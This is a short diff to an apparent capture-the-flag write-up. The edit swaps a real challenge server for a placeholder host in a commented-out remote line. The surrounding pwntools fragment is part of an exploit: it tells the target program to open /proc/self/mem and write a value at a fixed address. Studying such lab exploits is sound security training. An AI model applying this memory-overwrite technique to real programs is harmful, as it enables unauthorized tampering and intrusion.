@@ -70,7 +70,7 @@ kb_aliases:
 from pwn import *
 
 p = process("./pwn")
-# p = remote("challs.watctf.org", 2022)  # 原文远程为 ssh 型，按实际调整
+# p = remote("challs.example.org", 2022)  # 原文远程为 ssh 型，按实际调整
 
 sela(b"> ", b"open /proc/self/mem")
 sela(b"> ", b"set " + str(0x49704E).encode() + b" " + hex(0).encode())
